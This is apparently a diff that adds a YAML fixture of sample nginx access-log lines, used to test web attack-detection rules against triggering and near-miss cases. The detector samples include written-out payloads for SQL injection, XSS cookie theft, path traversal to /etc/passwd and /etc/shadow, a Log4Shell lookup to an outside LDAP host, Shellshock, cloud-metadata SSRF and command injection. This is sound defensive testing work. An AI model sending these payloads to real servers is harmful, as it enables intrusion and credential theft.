@@ -1,0 +1,261 @@
+# Web rules (nginx access log): samples each must fire on and near-misses
+# it must not (see tests/test_rule_samples.cpp for the format).
+
+- rule: HTTP_SQLI
+  parser: nginx-access
+  fires:
+    - name: a tautology in an id
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /item?id=1%27%20OR%20%271%27=%271 HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: UNION SELECT appended to a value
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /item?id=1%20UNION%20ALL%20SELECT%20username,password%20FROM%20users-- HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: time-based blind, double-encoded
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /item?id=1%2527%2520AND%2520SLEEP(5)--%2520 HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: in the User-Agent
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET / HTTP/1.1" 200 512 "-" "x'' OR 1=1-- "'
+    - name: sqlmap on a search box, four requests in a minute
+      ip: 203.0.113.9
+      repeat: 4
+      line: '203.0.113.9 - - [{nginx}] "GET /search?q=1%27%20AND%20{i}=CAST(version()%20AS%20int)-- HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+  quiet:
+    - name: SQL words typed into a search box once
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /search?q=select+the+best+plan+from+our+union+offers HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: an apostrophe in a name
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /people?name=O%27Brien HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: an ordinary page with a numeric id
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /item?id=1234&sort=price HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+
+- rule: HTTP_XSS
+  parser: nginx-access
+  fires:
+    - name: a script tag
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /page?ref=%3Cscript%3Ealert(1)%3C/script%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: an event handler on an image
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /page?ref=%22%3E%3Cimg%20src=x%20onerror=alert(document.cookie)%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: a javascript URL
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /go?next=javascript:alert(1) HTTP/1.1" 302 0 "-" "Mozilla/5.0"'
+  quiet:
+    - name: angle brackets in a comment about maths
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /search?q=a%3Cb%20and%20b%3Ec HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: an ordinary redirect target
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /go?next=/account/settings HTTP/1.1" 302 0 "-" "Mozilla/5.0"'
+
+- rule: HTTP_TRAVERSAL
+  parser: nginx-access
+  fires:
+    - name: climbing to /etc/passwd
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /download?file=../../../../etc/passwd HTTP/1.1" 404 0 "-" "Mozilla/5.0"'
+    - name: encoded, in the path
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /static/%2e%2e/%2e%2e/%2e%2e/etc/shadow HTTP/1.1" 404 0 "-" "Mozilla/5.0"'
+    - name: an absolute path into system folders
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /view?page=/proc/self/environ HTTP/1.1" 404 0 "-" "Mozilla/5.0"'
+  quiet:
+    - name: one level up inside the site
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /docs/../index.html HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: a file name with dots
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /download?file=report..final.v2.pdf HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+
+- rule: HTTP_JNDI
+  parser: nginx-access
+  fires:
+    - name: Log4Shell in the User-Agent
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET / HTTP/1.1" 200 512 "-" "${jndi:ldap://198.51.100.7:1389/a}"'
+    - name: obfuscated, in a parameter
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /?x=%24%7B%24%7Blower:j%7Dndi:ldap://198.51.100.7/a%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+  quiet:
+    - name: a template-looking dollar sign
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /price?amount=%24%7Btotal%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+
+- rule: HTTP_SHELLSHOCK
+  parser: nginx-access
+  fires:
+    - name: a function definition opening the User-Agent
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /cgi-bin/status HTTP/1.1" 404 0 "-" "() { :;}; /bin/bash -c \"cat /etc/passwd\""'
+  quiet:
+    - name: parentheses and braces in an ordinary User-Agent
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET / HTTP/1.1" 200 512 "-" "Mozilla/5.0 (X11; Linux x86_64) {custom}"'
+
+- rule: HTTP_METADATA_SSRF
+  parser: nginx-access
+  fires:
+    - name: the cloud metadata address in a URL parameter
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /fetch?url=http://169.254.169.254/latest/meta-data/iam/ HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: as a decimal number
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /fetch?url=http://2852039166/latest/meta-data/ HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: by name
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /fetch?url=http://metadata.google.internal/computeMetadata/v1/ HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+  quiet:
+    - name: an ordinary URL parameter
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /fetch?url=https://example.com/feed.xml HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+
+- rule: HTTP_CMD_INJECTION
+  parser: nginx-access
+  fires:
+    - name: a command after a semicolon
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /ping?host=127.0.0.1;cat%20/etc/passwd HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: command substitution
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /ping?host=%24(whoami) HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: a pipe
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /ping?host=127.0.0.1%7Cid HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+  quiet:
+    - name: a semicolon in a sentence typed into a comment box
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /comment?text=great+post;+thanks+a+lot HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: an ordinary host name
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /ping?host=example.com HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+
+- rule: HTTP_SCANNER
+  parser: nginx-access
+  fires:
+    - name: ten requests with sqlmap's User-Agent
+      ip: 203.0.113.9
+      repeat: 10
+      line: '203.0.113.9 - - [{nginx}] "GET /item?id={i} HTTP/1.1" 200 512 "-" "sqlmap/1.7.2#stable (https://sqlmap.org)"'
+    - name: ten from nuclei
+      ip: 203.0.113.9
+      repeat: 10
+      line: '203.0.113.9 - - [{nginx}] "GET /probe{i} HTTP/1.1" 404 0 "-" "Mozilla/5.0 (compatible; Nuclei - Open-source project (github.com/projectdiscovery/nuclei))"'
+  quiet:
+    - name: nine (someone trying a tool once on their own site)
+      ip: 203.0.113.9
+      repeat: 9
+      line: '203.0.113.9 - - [{nginx}] "GET /item?id={i} HTTP/1.1" 200 512 "-" "sqlmap/1.7.2#stable (https://sqlmap.org)"'
+    - name: a browser
+      ip: 203.0.113.9
+      repeat: 20
+      line: '203.0.113.9 - - [{nginx}] "GET /page{i} HTTP/1.1" 200 512 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:133.0) Gecko/20100101 Firefox/133.0"'
+    - name: a search engine crawler
+      ip: 203.0.113.9
+      repeat: 20
+      line: '203.0.113.9 - - [{nginx}] "GET /page{i} HTTP/1.1" 200 512 "-" "Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)"'
+
+- rule: HTTP_RECON
+  parser: nginx-access
+  fires:
+    - name: ten different missing pages in a minute
+      ip: 203.0.113.9
+      repeat: 10
+      line: '203.0.113.9 - - [{nginx}] "GET /probe{i}/admin.php HTTP/1.1" 404 0 "-" "Mozilla/5.0"'
+  quiet:
+    - name: nine missing pages
+      ip: 203.0.113.9
+      repeat: 9
+      line: '203.0.113.9 - - [{nginx}] "GET /probe{i}/admin.php HTTP/1.1" 404 0 "-" "Mozilla/5.0"'
+    - name: a broken theme (missing images, scripts and fonts)
+      ip: 203.0.113.9
+      repeat: 12
+      line: '203.0.113.9 - - [{nginx}] "GET /theme/img{i}.png HTTP/1.1" 404 0 "-" "Mozilla/5.0"'
+    - name: ten missing pages among many found ones
+      ip: 203.0.113.9
+      step: 0.1
+      lines:
+        - '203.0.113.9 - - [{nginx}] "GET /a0 HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [{nginx}] "GET /a1 HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [{nginx}] "GET /a2 HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [{nginx}] "GET /a3 HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [{nginx}] "GET /a4 HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [{nginx}] "GET /a5 HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [{nginx}] "GET /a6 HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [{nginx}] "GET /a7 HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [{nginx}] "GET /a8 HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [{nginx}] "GET /a9 HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [{nginx}] "GET /a10 HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [{nginx}] "GET /a11 HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [{nginx}] "GET /missing0 HTTP/1.1" 404 0 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [{nginx}] "GET /missing1 HTTP/1.1" 404 0 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [{nginx}] "GET /missing2 HTTP/1.1" 404 0 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [{nginx}] "GET /missing3 HTTP/1.1" 404 0 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [{nginx}] "GET /missing4 HTTP/1.1" 404 0 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [{nginx}] "GET /missing5 HTTP/1.1" 404 0 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [{nginx}] "GET /missing6 HTTP/1.1" 404 0 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [{nginx}] "GET /missing7 HTTP/1.1" 404 0 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [{nginx}] "GET /missing8 HTTP/1.1" 404 0 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [{nginx}] "GET /missing9 HTTP/1.1" 404 0 "-" "Mozilla/5.0"'
+
+- rule: HTTP_FLOOD
+  parser: nginx-access
+  fires:
+    - name: 300 pages in under 10 seconds from one address
+      ip: 203.0.113.9
+      step: 0.03
+      repeat: 300
+      line: '203.0.113.9 - - [{nginx}] "GET /page{i} HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+  quiet:
+    - name: 299
+      ip: 203.0.113.9
+      step: 0.03
+      repeat: 299
+      line: '203.0.113.9 - - [{nginx}] "GET /page{i} HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: 300 static files (one heavy page)
+      ip: 203.0.113.9
+      step: 0.03
+      repeat: 300
+      line: '203.0.113.9 - - [{nginx}] "GET /assets/a{i}.js HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+
+- rule: HTTP_FLOOD_DISTRIBUTED
+  parser: nginx-access
+  fires:
+    - name: 300 requests for one page from many addresses in 10 seconds
+      ip: any
+      step: 0.03
+      repeat: 300
+      line: '{ip} - - [{nginx}] "GET /login HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+  quiet:
+    - name: 300 requests spread over a minute
+      ip: any
+      step: 0.2
+      repeat: 300
+      line: '{ip} - - [{nginx}] "GET /login HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+
+- rule: HTTP_ANOMALY
+  parser: nginx-access
+  fires:
+    - name: overlong UTF-8, NUL bytes and double encoding, again and again
+      ip: 203.0.113.9
+      repeat: 4
+      line: '203.0.113.9 - - [{nginx}] "GET /f{i}?a=%2525c0%2525ae%2500%25c0%25ae HTTP/1.1" 404 0 "-" "Mozilla/5.0"'
+  quiet:
+    - name: one oddly encoded request
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /f?a=%2541 HTTP/1.1" 404 0 "-" "Mozilla/5.0"'
+
+- rule: HTTP_OVERSIZED
+  fires:
+    - name: a request line longer than nginx allows (the reader raises the event)
+      ip: 203.0.113.9
+      events:
+        - {type: http_oversized, ip: 203.0.113.9}
+  quiet:
+    - name: an ordinary request
+      ip: 203.0.113.9
+      parser: nginx-access
+      line: '203.0.113.9 - - [{nginx}] "GET / HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
